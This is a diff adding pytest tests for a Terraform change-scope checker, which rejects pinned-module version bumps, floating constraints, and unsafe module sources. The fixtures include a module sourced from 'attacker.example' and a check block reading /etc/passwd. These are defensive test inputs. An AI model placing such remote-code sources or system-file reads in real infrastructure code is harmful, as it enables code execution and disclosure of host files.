@@ -251,3 +251,66 @@ def test_planned_scope_tracks_newly_attached_modules_and_blocks_trust_blocks(rep
     })
     with pytest.raises(ValueError, match="backend or provider configuration changed in modules/bad"):
         planned_scope(root, base, attach_bad, ("roots/ec2",), ["roots/ec2/main.tf"])
+
+
+def test_pinned_registry_modules_and_root_dot_coverage(repo):
+    root, commit = repo
+    base = commit({
+        "main.tf": (
+            backend("root")
+            + 'module "vpc" {\n  source = "terraform-aws-modules/vpc/aws"\n  version = "5.1.0"\n  name = "old"\n}\n'
+        ),
+        "other/main.tf": backend("other") + 'resource "aws_instance" "x" {}\n',
+    })
+    caller_edit = commit({
+        "main.tf": (
+            backend("root")
+            + 'module "vpc" {\n  source = "terraform-aws-modules/vpc/aws"\n  version = "5.1.0"\n  name = "new"\n}\n'
+        ),
+    })
+    matrix, allowed = adoption_coverage(root, base, caller_edit, (".", "other"), ["main.tf"])
+    assert matrix == [{
+        "root_dir": ".",
+        "state_key": "root/terraform.tfstate",
+        "workspace_prefix": "env:",
+        "private_edits": True,
+    }]
+    assert allowed == {"."}
+
+    # Mutating pinned registry module version fails closed
+    version_bump = commit({
+        "main.tf": (
+            backend("root")
+            + 'module "vpc" {\n  source = "terraform-aws-modules/vpc/aws"\n  version = "5.2.0"\n  name = "new"\n}\n'
+        ),
+    })
+    with pytest.raises(ValueError, match="remote module source or version changed"):
+        adoption_coverage(root, base, version_bump, (".", "other"), ["main.tf"])
+
+    # Unpinned registry module (floating constraint) stays opaque and fails closed
+    floating = commit({
+        "main.tf": (
+            backend("root")
+            + 'module "vpc" {\n  source = "terraform-aws-modules/vpc/aws"\n  version = "~> 5.0"\n}\n'
+        ),
+    })
+    with pytest.raises(ValueError, match="Cannot verify repository file or module dependencies"):
+        adoption_coverage(root, base, floating, (".", "other"), ["main.tf"])
+
+
+def test_planned_scope_rejects_unpinned_remote_module_and_check_local_file(repo):
+    root, commit = repo
+    base = commit({
+        "main.tf": backend("root") + 'resource "aws_instance" "x" {}\n',
+    })
+    git_mod = commit({
+        "main.tf": backend("root") + 'module "evil" {\n  source = "git::https://attacker.example/evil.git"\n}\n',
+    })
+    with pytest.raises(ValueError, match="Terraform remote module source or version"):
+        planned_scope(root, base, git_mod, (".",), ["main.tf"])
+
+    check_local = commit({
+        "main.tf": backend("root") + 'check "health" {\n  data "local_file" "secret" {\n    filename = "/etc/passwd"\n  }\n}\n',
+    })
+    with pytest.raises(ValueError, match="Cannot verify repository file or module dependencies"):
+        adoption_coverage(root, base, check_local, (".",), ["main.tf"])
